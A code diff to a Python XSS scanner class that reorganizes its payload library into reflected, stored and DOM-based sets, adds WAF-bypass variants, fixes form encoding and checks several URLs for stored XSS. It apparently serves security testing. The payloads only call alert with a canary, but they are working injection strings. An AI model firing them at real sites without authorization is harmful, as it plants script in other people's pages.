@@ -19,59 +19,119 @@ console = Console()
 class ActiveScanner:
     CANARY_PREFIX = "mkz_t00l_"
     
-    # Comprehensive XSS payload library
+    # Organized XSS payloads by type: Reflected, Stored, DOM-based
+    # Each category has 20 payloads progressing from basic to WAF bypass
     XSS_PAYLOADS = {
-        "basic": [
-            "<script>alert('{canary}')</script>",
-            "<img src=x onerror=alert('{canary}')>",
-            "<svg onload=alert('{canary}')>",
-        ],
-        "attribute_escape": [
-            "'><script>alert('{canary}')</script>",
-            '"><script>alert(\'{canary}\')</script>',
-            "' autofocus onfocus=alert('{canary}')",
-            '" autofocus onfocus=alert(\'{canary}\')',
-        ],
-        "tag_specific": [
-            "<body onload=alert('{canary}')>",
-            "<input onfocus=alert('{canary}') autofocus>",
-            "<select onfocus=alert('{canary}') autofocus>",
-            "<textarea onfocus=alert('{canary}') autofocus>",
-            "<keygen onfocus=alert('{canary}') autofocus>",
-            "<marquee onstart=alert('{canary}')>",
-            "<details open ontoggle=alert('{canary}')>",
-        ],
-        "advanced": [
-            "<iframe src='javascript:alert(\"{canary}\")'></iframe>",
-            "<object data='javascript:alert(\"{canary}\")'></object>",
-            "<embed src='javascript:alert(\"{canary}\")'></embed>",
-            "<img src=x:alert(alt) onerror=eval(src) alt='{canary}'>",
-            "<svg><animate onbegin=alert('{canary}') attributeName=x dur=1s>",
-        ],
-        "obfuscation": [
-            "<script>alert(String.fromCharCode(109,107,122))</script>",  # 'mkz' in charcode
-            "<img src=x oneonerrorrror=alert('{canary}')>",
-            "<svg/onload=alert('{canary}')>",
-            "<img src=x onerror=\\u0061lert('{canary}')>",
-        ],
-        "protocol": [
-            "javascript:alert('{canary}')",
-            "data:text/html,<script>alert('{canary}')</script>",
-            "vbscript:alert('{canary}')",
-        ],
-        "polyglot": [
-            "'\"><img src=x onerror=alert('{canary}')>",
-            "javascript:/*--></title></style></textarea></script></xmp><svg/onload='+/\"/+/onmouseover=1/+/[*/[]/+alert('{canary}')//'>",
-        ],
-        "waf_bypass": [
-            "<img src='x' onerror='alert&#40;&#34;{canary}&#34;&#41;'>",
-            "<svg onload=alert&lpar;'{canary}'&rpar;>",
-            "<img src=x onerror=prompt`{canary}`>",
-            "<iframe srcdoc='<script>alert&lpar;parent.{canary}&rpar;</script>'>",
-        ],
-        "canary_only": [
-            "{canary}",  # Plain canary for basic reflection check
-        ]
+        "reflected": {
+            "description": "Optimized for reflected XSS - instant response detection",
+            "payloads": [
+                # Basic (1-5)
+                "<script>alert('{canary}')</script>",
+                "<img src=x onerror=alert('{canary}')>",
+                "<svg onload=alert('{canary}')>",
+                "<iframe src='javascript:alert(\"{canary}\")'></iframe>",
+                "<body onload=alert('{canary}')>",
+                
+                # Attribute breaking (6-10)
+                "'><script>alert('{canary}')</script>",
+                '"><script>alert(\'{canary}\')</script>',
+                "' autofocus onfocus=alert('{canary}')",
+                '" autofocus onfocus=alert(\'{canary}\')',
+                "'><img src=x onerror=alert('{canary}')>",
+                
+                # Alternative events (11-15)
+                "<input onfocus=alert('{canary}') autofocus>",
+                "<select onfocus=alert('{canary}') autofocus>",
+                "<textarea onfocus=alert('{canary}') autofocus>",
+                "<details open ontoggle=alert('{canary}')>",
+                "<marquee onstart=alert('{canary}')>",
+                
+                # WAF bypass - encoding (16-20)
+                "<img src=x onerror=\\u0061lert('{canary}')>",
+                "<img src='x' onerror='alert&#40;&#34;{canary}&#34;&#41;'>",
+                "<svg onload=alert&lpar;'{canary}'&rpar;>",
+                "<img src=x onerror=prompt`{canary}`>",
+                "<svg/onload=alert('{canary}')>",
+            ]
+        },
+        "stored": {
+            "description": "Optimized for stored XSS - persistent payloads",
+            "payloads": [
+                # Basic persistent (1-5)
+                "<script>alert('{canary}')</script>",
+                "<img src=x onerror=alert('{canary}')>",
+                "<svg onload=alert('{canary}')>",
+                "<<SCRIPT>alert('{canary}')//<</SCRIPT>",
+                "<img src='x' onerror='alert(\"{canary}\")'>",
+                
+                # Comment/post context (6-10)
+                "<b onmouseover=alert('{canary}')>click me</b>",
+                "<a href='javascript:alert(\"{canary}\")'>link</a>",
+                "<div onmouseover=alert('{canary}')>hover</div>",
+                "javascript:alert('{canary}')",
+                "<iframe src=javascript:alert('{canary}')>",
+                
+                # Delayed execution (11-15)
+                "<img src=x:alert onerror=eval(src) alt='{canary}'>",
+                "<svg><animate onbegin=alert('{canary}') attributeName=x dur=1s>",
+                "<input onfocus=alert('{canary}') autofocus>",
+                "<select autofocus onfocus=alert('{canary}')>",
+                "<textarea autofocus onfocus=alert('{canary}')>",
+                
+                # WAF bypass - stored (16-20)
+                "<<img src=x onerror=alert('{canary}')>>",
+                "<svg/onload=alert('{canary}')>",
+                "<img src=x oneonerrorrror=alert('{canary}')>",
+                "<iframe srcdoc='<script>alert(\"{canary}\")</script>'>",
+                "'><img src=x onerror=alert('{canary}')>",
+            ]
+        },
+        "dom": {
+            "description": "Optimized for DOM-based XSS - client-side sinks",
+            "payloads": [
+                # Hash/fragment based (1-5)
+                "<img src=x onerror=alert('{canary}')>",
+                "'-alert('{canary}')-'",
+                "';alert('{canary}');//",
+                "\"-alert('{canary}')//",
+                "</script><script>alert('{canary}')</script>",
+                
+                # JavaScript context (6-10)
+                "'-alert('{canary}')-'",
+                "\";alert('{canary}');//",
+                "'}};alert('{canary}');//",
+                "'}catch(e){{}}alert('{canary}');//",
+                "</script><script>alert('{canary}')</script>",
+                
+                # URL/hash manipulation (11-15)
+                "javascript:alert('{canary}')",
+                "data:text/html,<script>alert('{canary}')</script>",
+                "#<img src=x onerror=alert('{canary}')>",
+                "<svg onload=alert('{canary}')>",
+                "<img src onerror=alert('{canary}')>",
+                
+                # Advanced DOM (16-20)
+                "'-eval('ale'+'rt(\"{canary}\")')-'",
+                "\"-eval(atob('YWxlcnQoMSk='))-\"",
+                "'-Function('ale'+'rt(\"{canary}\")')()-'",
+                "';setTimeout('alert(\"{canary}\")',100);//",
+                "'-[]['constructor']['constructor']('alert(\"{canary}\")')()-'",
+            ]
+        },
+        "polyglot": {
+            "description": "Universal payloads for all XSS types",
+            "payloads": [
+                "'\"><img src=x onerror=alert('{canary}')>",
+                "javascript:/*--></title></style></textarea></script></xmp><svg/onload='+/\"/+/onmouseover=1/+/[*/[]/+alert('{canary}')//'>",
+                "'\"><script>alert('{canary}')</script>",
+                "'><img src=x onerror=alert('{canary}')>",
+                "\"><svg onload=alert('{canary}')>",
+            ]
+        },
+        "canary_only": {
+            "description": "Plain text - tests basic reflection",
+            "payloads": ["{canary}"]
+        }
     }
 
     def __init__(self, timeout=15):
@@ -125,6 +185,7 @@ class ActiveScanner:
                 if p_type == 0 or p_type == 'URL':  # URL parameter
                     params[p_name] = p_value
                 elif p_type == 1 or p_type == 'Body':  # Body parameter
+                    # IMPORTANT: Always include ALL body params, not just the injected one
                     body_params[p_name] = p_value
                 elif p_type == 2:  # Cookie - add to headers
                     if 'Cookie' in headers:
@@ -159,9 +220,43 @@ class ActiveScanner:
                     }
                     
                 elif "application/x-www-form-urlencoded" in content_type or not content_type:
-                    # Form-urlencoded (default for POST)
-                    from urllib.parse import urlencode
-                    data = urlencode(body_params)
+                    # Form-urlencoded - CRITICAL: Use original body and do string replacement
+                    # to avoid double-encoding already-encoded values
+                    original_body = req_data.get('body', '')
+                    
+                    if original_body and inject_param:
+                        # Parse original body to find param boundaries
+                        from urllib.parse import unquote, quote
+                        
+                        # Build new body by replacing only the injected parameter
+                        data = original_body
+                        for param_name, param_value in body_params.items():
+                            if param_name == inject_param:
+                                # This is the injected param - encode it properly
+                                encoded_value = quote(str(param_value), safe='')
+                            else:
+                                # For other params, try to preserve original encoding
+                                # First, check if it was already encoded in original body
+                                import re
+                                pattern = f'{re.escape(param_name)}=([^&]*)'
+                                match = re.search(pattern, original_body)
+                                if match:
+                                    # Use the original encoded value
+                                    encoded_value = match.group(1)
+                                else:
+                                    # Fallback: encode it
+                                    encoded_value = quote(str(param_value), safe='')
+                            
+                            # Replace in data string
+                            data = re.sub(
+                                f'{re.escape(param_name)}=[^&]*',
+                                f'{param_name}={encoded_value}',
+                                data
+                            )
+                    else:
+                        # No injection, just use all params
+                        from urllib.parse import urlencode
+                        data = urlencode(body_params)
                     
                 elif "text/xml" in content_type or "application/xml" in content_type:
                     # XML - preserve original body, do simple string replacement
@@ -250,61 +345,113 @@ class ActiveScanner:
                 params_to_test = parameters
         
         # Payload selection
-        console.print(f"\n[bold cyan]Payload categories available:[/bold cyan]")
-        payload_cats = list(self.XSS_PAYLOADS.keys())
-        for idx, cat in enumerate(payload_cats):
-            count = len(self.XSS_PAYLOADS[cat])
-            console.print(f"  {idx+1}. {cat.replace('_', ' ').title()} ({count} payloads)")
+        console.print(f"\n[bold cyan]XSS Type & Payload selection:[/bold cyan]")
+        payload_types = list(self.XSS_PAYLOADS.keys())
+        for idx, ptype in enumerate(payload_types):
+            desc = self.XSS_PAYLOADS[ptype].get('description', '')
+            count = len(self.XSS_PAYLOADS[ptype].get('payloads', []))
+            console.print(f"  {idx+1}. [bold]{ptype.title()}[/bold] - {desc}")
+            console.print(f"     [dim]({count} payloads)[/dim]")
         
-        console.print(f"  [dim]a. All categories ({sum(len(v) for v in self.XSS_PAYLOADS.values())} total)[/dim]")
-        console.print(f"  [dim]q. Quick test (basic + attribute_escape + canary_only)[/dim]")
+        console.print(f"  [dim]a. All types ({sum(len(v.get('payloads', [])) for v in self.XSS_PAYLOADS.values())} total)[/dim]")
+        console.print(f"  [dim]q. Quick auto-detect (reflected or stored based on method)[/dim]")
         
-        payload_input = Prompt.ask("\n[bold]Select categories (comma-separated numbers, 'a' for all, 'q' for quick)[/bold]", 
+        payload_input = Prompt.ask("\n[bold]Select XSS type (number, 'a' for all, 'q' for auto)[/bold]", 
                                    default="q")
         
         selected_payloads = []
+        xss_type_hint = "unknown"
+        
         if payload_input.lower() == 'a':
             # All payloads
-            for cat_payloads in self.XSS_PAYLOADS.values():
-                selected_payloads.extend(cat_payloads)
+            for payload_data in self.XSS_PAYLOADS.values():
+                selected_payloads.extend(payload_data.get('payloads', []))
+            xss_type_hint = "all"
         elif payload_input.lower() == 'q':
-            # Quick test - most common
-            selected_payloads.extend(self.XSS_PAYLOADS['basic'])
-            selected_payloads.extend(self.XSS_PAYLOADS['attribute_escape'])
-            selected_payloads.extend(self.XSS_PAYLOADS['canary_only'])
+            # Auto-detect based on method and URL
+            if method == 'POST' and ('/comment' in url or '/post' in url or '/add' in url):
+                # Likely stored XSS
+                selected_payloads = self.XSS_PAYLOADS['stored']['payloads'].copy()
+                xss_type_hint = "stored"
+                console.print("[dim]→ Auto-selected: Stored XSS payloads[/dim]")
+            else:
+                # Likely reflected XSS
+                selected_payloads = self.XSS_PAYLOADS['reflected']['payloads'].copy()
+                xss_type_hint = "reflected"
+                console.print("[dim]→ Auto-selected: Reflected XSS payloads[/dim]")
         else:
             try:
                 indices = [int(x.strip())-1 for x in payload_input.split(',')]
                 for idx in indices:
-                    if 0 <= idx < len(payload_cats):
-                        selected_payloads.extend(self.XSS_PAYLOADS[payload_cats[idx]])
+                    if 0 <= idx < len(payload_types):
+                        ptype = payload_types[idx]
+                        selected_payloads.extend(self.XSS_PAYLOADS[ptype]['payloads'])
+                        xss_type_hint = ptype
             except:
-                console.print("[red]Invalid input, using quick test[/red]")
-                selected_payloads.extend(self.XSS_PAYLOADS['basic'])
-                selected_payloads.extend(self.XSS_PAYLOADS['canary_only'])
+                console.print("[red]Invalid input, using auto-detect[/red]")
+                selected_payloads = self.XSS_PAYLOADS['reflected']['payloads'].copy()
+                xss_type_hint = "reflected"
         
         console.print(f"\n[dim]Testing {len(params_to_test)} parameter(s) with {len(selected_payloads)} payload(s)[/dim]")
+        
+        # For stored XSS, offer to stop after first successful storage
+        stop_after_stored = False
+        if xss_type_hint in ['stored', 'all']:
+            stop_after_stored = Confirm.ask(
+                "[yellow]Stop testing after first stored XSS found?[/yellow] [dim](prevents spam)[/dim]", 
+                default=True
+            )
         
         # Debug mode
         debug_mode = Confirm.ask("[dim]Enable debug mode?[/dim]", default=False)
         
-        # Stored XSS check URL
-        from urllib.parse import urlparse
+        # Smart stored XSS check URL detection
+        from urllib.parse import urlparse, parse_qs
         parsed = urlparse(url)
         
-        # Smart detection of where stored XSS might appear
-        if '/comment' in url or '/post' in url:
-            # For comment/post endpoints, check the post page
-            import re
-            post_id_match = re.search(r'postId=(\d+)', url)
-            if post_id_match:
-                check_url = f"{parsed.scheme}://{parsed.netloc}/post?postId={post_id_match.group(1)}"
-            else:
-                check_url = f"{parsed.scheme}://{parsed.netloc}/post"
-        else:
-            check_url = f"{parsed.scheme}://{parsed.netloc}{parsed.path}"
+        # Try to intelligently determine where stored XSS will appear
+        check_urls = []
         
-        console.print(f"[yellow]💡 Tip:[/yellow] For stored XSS, checking: [dim]{check_url}[/dim]\n")
+        if '/comment' in url.lower() or '/post' in url.lower():
+            # Extract postId from URL or body params
+            post_id = None
+            
+            # Check URL parameters first
+            query_params = parse_qs(parsed.query)
+            if 'postId' in query_params:
+                post_id = query_params['postId'][0]
+            
+            # Check body parameters from session data
+            if not post_id:
+                for p in parameters:
+                    if p.get('name', '').lower() == 'postid':
+                        post_id = p.get('value')
+                        break
+            
+            if post_id:
+                check_urls.append(f"{parsed.scheme}://{parsed.netloc}/post?postId={post_id}")
+                console.print(f"[yellow]💡 Detected stored XSS context:[/yellow] Post #{post_id}")
+            else:
+                # Fallback: try common patterns
+                check_urls.append(f"{parsed.scheme}://{parsed.netloc}/post")
+                check_urls.append(f"{parsed.scheme}://{parsed.netloc}/posts")
+                check_urls.append(f"{parsed.scheme}://{parsed.netloc}/")
+        
+        elif '/add' in url.lower() or '/create' in url.lower():
+            # Creation endpoints - check main page
+            check_urls.append(f"{parsed.scheme}://{parsed.netloc}/")
+            check_urls.append(f"{parsed.scheme}://{parsed.netloc}{parsed.path.rsplit('/', 1)[0]}")
+        
+        else:
+            # Default: check the same URL and base URL
+            check_urls.append(url)
+            check_urls.append(f"{parsed.scheme}://{parsed.netloc}{parsed.path}")
+        
+        # Remove duplicates while preserving order
+        seen = set()
+        check_urls = [x for x in check_urls if not (x in seen or seen.add(x))]
+        
+        console.print(f"[dim]Will check for stored XSS at: {', '.join(check_urls[:2])}{'...' if len(check_urls) > 2 else ''}[/dim]\n")
         
         results_table = Table(title="🛡️ XSS Verification Results", box=box.SIMPLE)
         results_table.add_column("Parameter", style="cyan", width=15)
@@ -352,7 +499,10 @@ class ActiveScanner:
                     resp_headers = dict(response.headers)
                     
                     if debug_mode:
-                        console.print(f"[dim]Response length: {len(resp_text)} chars[/dim]")
+                        console.print(f"[dim]Response status: {response.status_code}, length: {len(resp_text)} chars[/dim]")
+                        # Detect failed submissions (very short responses usually mean errors)
+                        if len(resp_text) < 100:
+                            console.print(f"[yellow]⚠ Suspicious short response (possible error): {resp_text[:100]}[/yellow]")
                         if p_name in resp_text or canary in resp_text or payload in resp_text:
                             console.print(f"[dim]Response contains parameter name or payload![/dim]")
 
@@ -408,59 +558,80 @@ class ActiveScanner:
                             console.print("[bold red]✓ REFLECTED (Header)![/bold red]")
                             break
 
-                    if best_reflected["status"] == "[red]VULNERABLE[/red]":
-                        break  # Found reflected vuln
-
-                    # STEP 2: Check for STORED XSS (only on first payload to save time)
-                    if payload_idx == 0:
-                        console.print("[dim]Checking if stored...[/dim]", end=" ")
-                        import time
-                        time.sleep(1)  # Give backend time to process
+                    # STEP 2: Check for STORED XSS
+                    # For stored XSS, check after EVERY payload (not just first)
+                    # Skip if we already found a stored vuln and user wants to stop
+                    if xss_type_hint in ['stored', 'all']:
+                        # Detect submission failure (short response = likely error)
+                        submission_likely_failed = len(resp_text) < 100 and response.status_code not in [200, 302]
                         
-                        try:
-                            stored_req_args = {
-                                "method": "GET",
-                                "url": check_url,
-                                "headers": req_args.get("headers", {}),
-                                "params": {},
-                                "data": ""
-                            }
-                            
-                            stored_response = self.session.request(**stored_req_args, timeout=self.timeout)
-                            stored_text = stored_response.text
-                            
-                            if payload in stored_text:
-                                idx = stored_text.find(payload)
-                                context = stored_text[max(0, idx-40):min(len(stored_text), idx+len(payload)+40)]
-                                
-                                best_stored = {
-                                    "status": "[red]STORED VULN![/red]",
-                                    "payload": payload,
-                                    "location": f"Persistent at {check_url[:40]}..."
-                                }
-                                console.print("[bold red]💥 STORED XSS![/bold red]")
-                                vulnerabilities_found.append({
-                                    "type": "Stored XSS",
-                                    "param": p_name,
-                                    "payload": payload,
-                                    "location": f"Appears on {check_url}"
-                                })
-                                break
-                                
-                            elif canary in stored_text:
-                                if best_stored["status"] == "Not Stored":
-                                    best_stored = {
-                                        "status": "[yellow]Stored (filtered)[/yellow]",
-                                        "payload": payload,
-                                        "location": "Canary persists, tags removed"
-                                    }
-                                    console.print("[yellow]⚠ Stored but filtered[/yellow]")
-                            else:
-                                console.print("[green]Not stored[/green]")
-                        except Exception as e:
+                        if submission_likely_failed:
                             if debug_mode:
-                                console.print(f"[dim]Error checking stored: {e}[/dim]")
-                            console.print("[yellow]Check failed[/yellow]")
+                                console.print(f"[yellow]⚠ Submission may have failed (status {response.status_code})[/yellow]")
+                            # Don't check for stored if submission failed
+                        elif best_stored["status"] != "[red]STORED VULN![/red]":
+                            console.print("[dim]Checking if stored...[/dim]", end=" ")
+                            import time
+                            time.sleep(0.5)  # Brief wait for backend processing
+                            
+                            stored_found = False
+                            for check_url in check_urls:
+                                try:
+                                    stored_req_args = {
+                                        "method": "GET",
+                                        "url": check_url,
+                                        "headers": req_args.get("headers", {}),
+                                        "params": {},
+                                        "data": ""
+                                    }
+                                    
+                                    stored_response = self.session.request(**stored_req_args, timeout=self.timeout)
+                                    stored_text = stored_response.text
+                                    
+                                    if debug_mode:
+                                        console.print(f"[dim]Checked {check_url}: {len(stored_text)} chars, status {stored_response.status_code}[/dim]")
+                                    
+                                    if payload in stored_text:
+                                        idx = stored_text.find(payload)
+                                        context = stored_text[max(0, idx-40):min(len(stored_text), idx+len(payload)+40)]
+                                        
+                                        best_stored = {
+                                            "status": "[red]STORED VULN![/red]",
+                                            "payload": payload,
+                                            "location": f"Persistent at {check_url[:40]}..."
+                                        }
+                                        console.print(f"[bold red]💥 STORED XSS![/bold red]")
+                                        vulnerabilities_found.append({
+                                            "type": "Stored XSS",
+                                            "param": p_name,
+                                            "payload": payload,
+                                            "location": f"Appears on {check_url}"
+                                        })
+                                        stored_found = True
+                                        break  # Break from check_urls loop
+                                        
+                                    elif canary in stored_text:
+                                        if best_stored["status"] == "Not Stored":
+                                            best_stored = {
+                                                "status": "[yellow]Stored (filtered)[/yellow]",
+                                                "payload": payload,
+                                                "location": "Canary persists, tags removed"
+                                            }
+                                            console.print(f"[yellow]⚠ Filtered[/yellow]")
+                                            stored_found = True
+                                            break  # Break from check_urls loop
+                                except Exception as e:
+                                    if debug_mode:
+                                        console.print(f"[dim]Error checking {check_url}: {e}[/dim]")
+                                    continue
+                            
+                            if not stored_found:
+                                console.print("[green]Not stored[/green]")
+                            
+                            # If we found stored XSS and user wants to stop, break the payload loop
+                            if best_stored["status"] == "[red]STORED VULN![/red]" and stop_after_stored:
+                                console.print(f"[yellow]→ Stopping (found stored XSS, use to avoid spam)[/yellow]")
+                                break
 
                 except requests.exceptions.Timeout:
                     console.print("[red]Timeout[/red]")
